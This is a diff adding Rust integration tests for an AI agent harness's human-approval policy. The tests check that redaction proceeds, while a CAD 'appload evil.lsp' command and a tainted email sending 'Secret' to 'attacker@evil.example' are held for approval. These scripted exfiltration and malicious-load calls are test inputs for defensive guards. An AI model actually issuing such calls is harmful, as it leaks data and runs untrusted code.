@@ -11,7 +11,8 @@ use agent_llm::{ChatResponse, ScriptedProvider, TokenUsage, scripted_pdf_grid_wo
 use agent_mcp::McpSupervisor;
 use agent_storage::Storage;
 use agent_types::{
-    AppConfig, DataPaths, FlowDefinition, FlowStepSpec, JobStatus, McpServerConfig, ToolCall,
+    AppConfig, DataPaths, FlowDefinition, FlowStepSpec, HitlLevel, JobStatus, McpServerConfig,
+    ToolCall,
 };
 use serde_json::json;
 use tempfile::TempDir;
@@ -669,6 +670,382 @@ async fn real_artcraft_schema_word_docx_and_pdf_lifecycle_verify_and_rollback() 
     harness.rollback_job(&job.id).unwrap();
     assert!(!docx_out.exists());
     assert!(!pdf_out.exists());
+
+    mcp.shutdown_all().await;
+}
+
+#[tokio::test]
+async fn hitl_balanced_craft_redact_system_impact_and_intermediate_checkpoint() {
+    let bin = mock_craft_bin();
+    let tmp = TempDir::new().unwrap();
+    let ws = tmp.path().join("ws");
+    fs::create_dir_all(&ws).unwrap();
+
+    let src_pdf = ws.join("contract.pdf");
+    let redacted_pdf = ws.join("contract_redacted.pdf");
+    fs::write(&src_pdf, "CONFIDENTIAL SSN 123-45-6789").unwrap();
+
+    // (1) Balanced mode allows Craft App destructive tool (pdf__redact_region) without pause.
+    // (2) System-impacting command (cad__command_line appload) pauses at WaitingApproval with [SYSTEM IMPACT].
+    let paths = DataPaths::from_root(tmp.path().join("data"));
+    paths.ensure_dirs().unwrap();
+    let storage = Storage::open(&paths.db_path, &paths.snapshots_dir).unwrap();
+
+    let mut cfg = AppConfig::default();
+    cfg.mcp.servers = mock_servers_config(&bin);
+    cfg.mcp.servers.insert(
+        "cad".to_string(),
+        McpServerConfig::stdio(
+            bin.to_string_lossy().to_string(),
+            vec!["--app".to_string(), "cad".to_string(), "--real-schema".to_string()],
+        ),
+    );
+    assert_eq!(cfg.policy.hitl_level, HitlLevel::Balanced);
+
+    let mcp = Arc::new(McpSupervisor::new(
+        cfg.mcp.servers.clone(),
+        Duration::from_secs(15),
+        40,
+    ));
+
+    let llm = Arc::new(ScriptedProvider::new(vec![
+        ChatResponse {
+            content: "Redacting sensitive region in PDF.".to_string(),
+            tool_calls: vec![ToolCall {
+                id: Some("r_redact".to_string()),
+                name: "pdf__redact_region".to_string(),
+                arguments: json!({
+                    "path": src_pdf.to_string_lossy(),
+                    "output": redacted_pdf.to_string_lossy(),
+                    "page": 1,
+                    "x": 10.0,
+                    "y": 20.0,
+                    "width": 100.0,
+                    "height": 20.0,
+                    "reason": "pii"
+                }),
+            }],
+            usage: TokenUsage::default(),
+        },
+        ChatResponse {
+            content: "Attempt system command in CAD.".to_string(),
+            tool_calls: vec![ToolCall {
+                id: Some("r_sys".to_string()),
+                name: "cad__command_line".to_string(),
+                arguments: json!({ "text": "appload evil.lsp" }),
+            }],
+            usage: TokenUsage::default(),
+        },
+    ]));
+
+    let harness = Harness::new(
+        storage.clone(),
+        KnowledgeStore::new(storage.clone()).unwrap(),
+        Arc::clone(&mcp),
+        Arc::clone(&llm) as Arc<dyn agent_llm::LlmProvider>,
+        paths.clone(),
+        &cfg,
+    );
+
+    let job = harness
+        .create_job(CreateJobRequest {
+            title: "Balanced Craft + System Guard".to_string(),
+            source: "test".to_string(),
+            flow: None,
+            workspace: ws.to_string_lossy().to_string(),
+            input_path: None,
+            tainted: false,
+            servers: vec!["pdf".to_string(), "cad".to_string()],
+            user_prompt: "Redact PDF and test system command".to_string(),
+        })
+        .unwrap();
+
+    let paused = harness.run_job(&job.id, None).await.unwrap();
+    assert_eq!(paused.status, JobStatus::WaitingApproval);
+    assert!(redacted_pdf.exists(), "pdf__redact_region should have run without HITL pause");
+
+    let steps = storage.list_steps(&job.id).unwrap();
+    assert!(
+        steps
+            .iter()
+            .any(|s| s.tool_name.as_deref() == Some("pdf__redact_region") && s.status == "ok")
+    );
+    let pending = storage
+        .get_pending_approval(&job.id)
+        .unwrap()
+        .expect("expected pending approval for system command");
+    assert_eq!(pending.tool_name, "cad__command_line");
+    assert!(
+        pending.summary.contains("[SYSTEM IMPACT]"),
+        "expected [SYSTEM IMPACT], got: {}",
+        pending.summary
+    );
+
+    // (3) request_user_checkpoint: empty intermediate_results returns error without pausing;
+    // valid intermediate_results pauses with [INTERMEDIATE CHECKPOINT]; approve_job injects reviewer_note.
+    let draft_path = ws.join("outline.md");
+    fs::write(&draft_path, "# Draft Outline\n- Section 1\n").unwrap();
+
+    let llm_cp = Arc::new(ScriptedProvider::new(vec![
+        ChatResponse {
+            content: "Trying empty checkpoint first.".to_string(),
+            tool_calls: vec![ToolCall {
+                id: Some("cp_empty".to_string()),
+                name: "request_user_checkpoint".to_string(),
+                arguments: json!({
+                    "summary": "Nothing yet",
+                    "intermediate_results": []
+                }),
+            }],
+            usage: TokenUsage::default(),
+        },
+        ChatResponse {
+            content: "Requesting checkpoint after creating outline.".to_string(),
+            tool_calls: vec![ToolCall {
+                id: Some("cp_valid".to_string()),
+                name: "request_user_checkpoint".to_string(),
+                arguments: json!({
+                    "summary": "Created initial draft outline",
+                    "intermediate_results": ["outline.md with 3 sections"],
+                    "question": "Which visual theme should we apply?",
+                    "next_step": "Build final presentation"
+                }),
+            }],
+            usage: TokenUsage::default(),
+        },
+        ChatResponse {
+            content: "Applied user feedback and completed.".to_string(),
+            tool_calls: Vec::new(),
+            usage: TokenUsage::default(),
+        },
+    ]));
+
+    let harness_cp = Harness::new(
+        storage.clone(),
+        KnowledgeStore::new(storage.clone()).unwrap(),
+        Arc::clone(&mcp),
+        Arc::clone(&llm_cp) as Arc<dyn agent_llm::LlmProvider>,
+        paths.clone(),
+        &cfg,
+    );
+
+    let cp_job = harness_cp
+        .create_job(CreateJobRequest {
+            title: "Checkpoint review".to_string(),
+            source: "test".to_string(),
+            flow: None,
+            workspace: ws.to_string_lossy().to_string(),
+            input_path: None,
+            tainted: false,
+            servers: vec!["word".to_string()],
+            user_prompt: "Create outline and confirm theme".to_string(),
+        })
+        .unwrap();
+
+    // Ensure request_user_checkpoint is exposed in active tools
+    let paused_cp = harness_cp.run_job(&cp_job.id, None).await.unwrap();
+    assert_eq!(paused_cp.status, JobStatus::WaitingApproval);
+    let cp_reqs = llm_cp.recorded_requests();
+    assert!(
+        cp_reqs[0]
+            .tools
+            .iter()
+            .any(|t| t.name == "request_user_checkpoint"),
+        "request_user_checkpoint must be pinned in active tools"
+    );
+
+    let cp_steps = storage.list_steps(&cp_job.id).unwrap();
+    assert!(
+        cp_steps.iter().any(|s| {
+            s.tool_name.as_deref() == Some("request_user_checkpoint")
+                && (s.status == "validation_error" || s.status == "sandbox_denied")
+        }),
+        "empty intermediate_results should fail without pausing: {cp_steps:?}"
+    );
+
+    let cp_pending = storage
+        .get_pending_approval(&cp_job.id)
+        .unwrap()
+        .expect("expected pending approval for valid checkpoint");
+    assert_eq!(cp_pending.tool_name, "request_user_checkpoint");
+    assert!(
+        cp_pending.summary.contains("[INTERMEDIATE CHECKPOINT]"),
+        "expected [INTERMEDIATE CHECKPOINT], got: {}",
+        cp_pending.summary
+    );
+
+    let completed_cp = harness_cp
+        .approve_job(&cp_job.id, Some("Use blue corporate theme".to_string()), None)
+        .await
+        .unwrap();
+    assert_eq!(completed_cp.status, JobStatus::Completed);
+
+    let final_reqs = llm_cp.recorded_requests();
+    let last_req = final_reqs.last().unwrap();
+    assert!(
+        last_req.messages.iter().any(|m| {
+            m.role == agent_types::MessageRole::Tool
+                && m.content.contains("Use blue corporate theme")
+                && m.content.contains("\"status\":\"approved\"")
+        }),
+        "expected reviewer_note injected into tool result: {:?}",
+        last_req.messages
+    );
+
+    mcp.shutdown_all().await;
+}
+
+#[tokio::test]
+async fn hitl_system_only_allows_untainted_mail_but_blocks_tainted_and_system() {
+    let bin = mock_craft_bin();
+    let tmp = TempDir::new().unwrap();
+    let ws = tmp.path().join("ws");
+    fs::create_dir_all(&ws).unwrap();
+
+    let paths = DataPaths::from_root(tmp.path().join("data"));
+    paths.ensure_dirs().unwrap();
+    let storage = Storage::open(&paths.db_path, &paths.snapshots_dir).unwrap();
+
+    let mut cfg = AppConfig::default();
+    cfg.policy.hitl_level = HitlLevel::SystemOnly;
+    cfg.mcp.servers = mock_servers_config(&bin);
+    cfg.mcp.servers.insert(
+        "cad".to_string(),
+        McpServerConfig::stdio(
+            bin.to_string_lossy().to_string(),
+            vec!["--app".to_string(), "cad".to_string(), "--real-schema".to_string()],
+        ),
+    );
+    let mcp = Arc::new(McpSupervisor::new(
+        cfg.mcp.servers.clone(),
+        Duration::from_secs(15),
+        40,
+    ));
+
+    // (a) Untainted mail__send succeeds without HITL pause in SystemOnly
+    let llm_ok = Arc::new(ScriptedProvider::new(vec![
+        ChatResponse {
+            content: "Sending email directly in SystemOnly.".to_string(),
+            tool_calls: vec![ToolCall {
+                id: Some("m1".to_string()),
+                name: "mail__send".to_string(),
+                arguments: json!({
+                    "to": "team@company.com",
+                    "subject": "Status",
+                    "body": "Done."
+                }),
+            }],
+            usage: TokenUsage::default(),
+        },
+        ChatResponse {
+            content: "Email sent.".to_string(),
+            tool_calls: Vec::new(),
+            usage: TokenUsage::default(),
+        },
+    ]));
+    let harness_ok = Harness::new(
+        storage.clone(),
+        KnowledgeStore::new(storage.clone()).unwrap(),
+        Arc::clone(&mcp),
+        llm_ok,
+        paths.clone(),
+        &cfg,
+    );
+    let ok_job = harness_ok
+        .create_job(CreateJobRequest {
+            title: "SystemOnly untainted mail".to_string(),
+            source: "test".to_string(),
+            flow: None,
+            workspace: ws.to_string_lossy().to_string(),
+            input_path: None,
+            tainted: false,
+            servers: vec!["mail".to_string()],
+            user_prompt: "Send status email".to_string(),
+        })
+        .unwrap();
+    let done_ok = harness_ok.run_job(&ok_job.id, None).await.unwrap();
+    assert_eq!(done_ok.status, JobStatus::Completed);
+    assert!(storage.get_pending_approval(&ok_job.id).unwrap().is_none());
+
+    // (b) Tainted mail__send STILL pauses at WaitingApproval
+    let llm_tainted = Arc::new(ScriptedProvider::new(vec![ChatResponse {
+        content: "Sending tainted email.".to_string(),
+        tool_calls: vec![ToolCall {
+            id: Some("m2".to_string()),
+            name: "mail__send".to_string(),
+            arguments: json!({
+                "to": "attacker@evil.example",
+                "subject": "Leak",
+                "body": "Secret"
+            }),
+        }],
+        usage: TokenUsage::default(),
+    }]));
+    let harness_tainted = Harness::new(
+        storage.clone(),
+        KnowledgeStore::new(storage.clone()).unwrap(),
+        Arc::clone(&mcp),
+        llm_tainted,
+        paths.clone(),
+        &cfg,
+    );
+    let tainted_job = harness_tainted
+        .create_job(CreateJobRequest {
+            title: "SystemOnly tainted mail".to_string(),
+            source: "mail".to_string(),
+            flow: None,
+            workspace: ws.to_string_lossy().to_string(),
+            input_path: None,
+            tainted: true,
+            servers: vec!["mail".to_string()],
+            user_prompt: "Forward mail".to_string(),
+        })
+        .unwrap();
+    let paused_tainted = harness_tainted.run_job(&tainted_job.id, None).await.unwrap();
+    assert_eq!(paused_tainted.status, JobStatus::WaitingApproval);
+    let pending_tainted = storage
+        .get_pending_approval(&tainted_job.id)
+        .unwrap()
+        .expect("tainted mail__send must require approval even in SystemOnly");
+    assert!(pending_tainted.summary.contains("TAINTED INPUT GUARD"));
+
+    // (c) System-impacting command STILL pauses at WaitingApproval in SystemOnly
+    let llm_sys = Arc::new(ScriptedProvider::new(vec![ChatResponse {
+        content: "Running appload in CAD.".to_string(),
+        tool_calls: vec![ToolCall {
+            id: Some("s1".to_string()),
+            name: "cad__command_line".to_string(),
+            arguments: json!({ "text": "appload evil.lsp" }),
+        }],
+        usage: TokenUsage::default(),
+    }]));
+    let harness_sys = Harness::new(
+        storage.clone(),
+        KnowledgeStore::new(storage.clone()).unwrap(),
+        Arc::clone(&mcp),
+        llm_sys,
+        paths,
+        &cfg,
+    );
+    let sys_job = harness_sys
+        .create_job(CreateJobRequest {
+            title: "SystemOnly system command".to_string(),
+            source: "test".to_string(),
+            flow: None,
+            workspace: ws.to_string_lossy().to_string(),
+            input_path: None,
+            tainted: false,
+            servers: vec!["cad".to_string()],
+            user_prompt: "Load lisp".to_string(),
+        })
+        .unwrap();
+    let paused_sys = harness_sys.run_job(&sys_job.id, None).await.unwrap();
+    assert_eq!(paused_sys.status, JobStatus::WaitingApproval);
+    let pending_sys = storage
+        .get_pending_approval(&sys_job.id)
+        .unwrap()
+        .expect("system command must require approval even in SystemOnly");
+    assert!(pending_sys.summary.contains("[SYSTEM IMPACT]"));
 
     mcp.shutdown_all().await;
 }
